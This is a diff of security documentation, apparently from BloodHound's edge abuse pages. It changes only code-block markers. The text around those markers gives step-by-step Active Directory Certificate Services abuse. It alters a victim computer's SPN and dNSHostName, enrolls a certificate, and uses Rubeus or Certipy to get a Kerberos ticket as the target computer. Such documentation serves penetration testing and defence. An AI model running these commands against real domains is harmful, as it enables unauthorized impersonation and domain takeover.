@@ -26,7 +26,7 @@ Step 1: Remove SPNs including `dNSHostName` on victim.
 
 Set SPN of the victim computer using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'serviceprincipalname'='HOST/victim'}
 ```
 
@@ -34,7 +34,7 @@ Step 2: Set `dNSHostName` of victim computer to targeted computer's `dNSHostName
 
 Set the `dNSHostName` of the victim computer using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'dnshostname'='target.corp.local'}
 ```
 Step 3: Check if the `mail` attribute of victim must be set and set it if required.
@@ -43,7 +43,7 @@ Step 3: Check if the `mail` attribute of victim must be set and set it if requir
 
 Check if the victim has the `mail` attribute set using PowerView:
 
-```PowerShell
+```PowerShell inline
 Get-DomainObject -Identity VICTIM -Properties mail
 ```
 
@@ -51,7 +51,7 @@ If the victim has the `mail` attribute set, continue to Step 4.
 
 If the victim does not has the `mail` attribute set, set it to a dummy mail using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'mail'='dummy@mail.com'}
 ```
 Step 4: Obtain a session as victim.
@@ -62,7 +62,7 @@ Step 5: Enroll certificate as victim.
 
 Use Certify (2.0) as the victim computer to request enrollment in the affected template, specifying the affected [EnterpriseCA](/resources/nodes/enterprise-ca):
 
-```cmd
+```cmd inline
 Certify.exe request --ca SERVER\CA-NAME --template TEMPLATE --machine
 ```
 The certificate PFX is printed to the console in a base64-encoded format.
@@ -71,10 +71,10 @@ Step 6 (optional): Set `dNSHostName` and SPN of victim to the previous values.
 
 To avoid issues in the environment, set the `dNSHostName` and SPN of the victim computer back to its previous values using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'dnshostname'='victim.corp.local'}
 ```
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'serviceprincipalname'='HOST/victim'}
 ```
 
@@ -82,7 +82,7 @@ Step 7: Perform Kerberos authentication as targeted computer against affected DC
 
 Use Rubeus to request a ticket granting ticket (TGT) from an affected DC, specifying the target identity to impersonate and the base64-encoded certificate obtained in Step 5:
 
-```cmd
+```cmd inline
 Rubeus.exe asktgt /certificate:<cert base64> /user:TARGET$ /domain:DOMAIN /dc:DOMAIN_CONTROLLER
 ```
 
@@ -94,7 +94,7 @@ Step 1: Remove SPNs including `dNSHostName` on victim.
 
 Remove SPN entries with ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: VICTIM-DN\nchangetype: modify\ndelete: servicePrincipalName\nservicePrincipalName: SPN" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 
@@ -102,7 +102,7 @@ Step 2: Set `dNSHostName` of victim computer to targeted computer's `dNSHostName
 
 Set the `dNSHostName` of the victim computer using Certipy:
 
-```bash
+```bash inline
 certipy account update -username ATTACKER@CORP.LOCAL -password PWD -user VICTIM -dns TARGET.CORP.LOCAL
 ```
 Step 3: Check if the `mail` attribute of victim must be set and set it if required.
@@ -111,7 +111,7 @@ Step 3: Check if the `mail` attribute of victim must be set and set it if requir
 
 Check if the victim has the `mail` attribute set using ldapsearch:
 
-```bash
+```bash inline
 ldapsearch -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME -b "VICTIM-DN" mail
 ```
 
@@ -119,7 +119,7 @@ If the victim has the `mail` attribute set, continue to Step 4.
 
 If the victim does not has the `mail` attribute set, set it to a dummy mail using ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: VICTIM-DN\nchangetype: modify\nreplace: mail\nmail: test@mail.com" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 
@@ -131,24 +131,24 @@ Step 5: Enroll certificate as victim.
 
 Use Certipy as the victim principal to request enrollment in the affected template, specifying the affected [EnterpriseCA](/resources/nodes/enterprise-ca):
 
-```bash
+```bash inline
 certipy req -u VICTIM@CORP.LOCAL -p PWD -ca CA-NAME -target SERVER -template TEMPLATE
 ```
 Step 6 (optional): Set `dNSHostName` and SPN of victim to the previous values.
 
 To avoid issues in the environment, set the `dNSHostName` and SPN of the victim computer back to its previous value using Certipy and ldapmodify:
 
-```bash
+```bash inline
 certipy account update -username ATTACKER@CORP.LOCAL -password PWD -user VICTIM -dns VICTIM.CORP.LOCAL
 ```
-```bash
+```bash inline
 echo -e "dn: VICTIM-DN\nchangetype: modify\nadd: servicePrincipalName\nservicePrincipalName: SPN" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 Step 7: Perform Kerberos authentication as targeted computer against affected DC using certificate.
 
 Request a ticket granting ticket (TGT) from an affected DC, specifying the certificate created in Step 5 and the IP of an affected DC:
 
-```bash
+```bash inline
 certipy auth -pfx TARGET.pfx -dc-ip IP
 ```
 
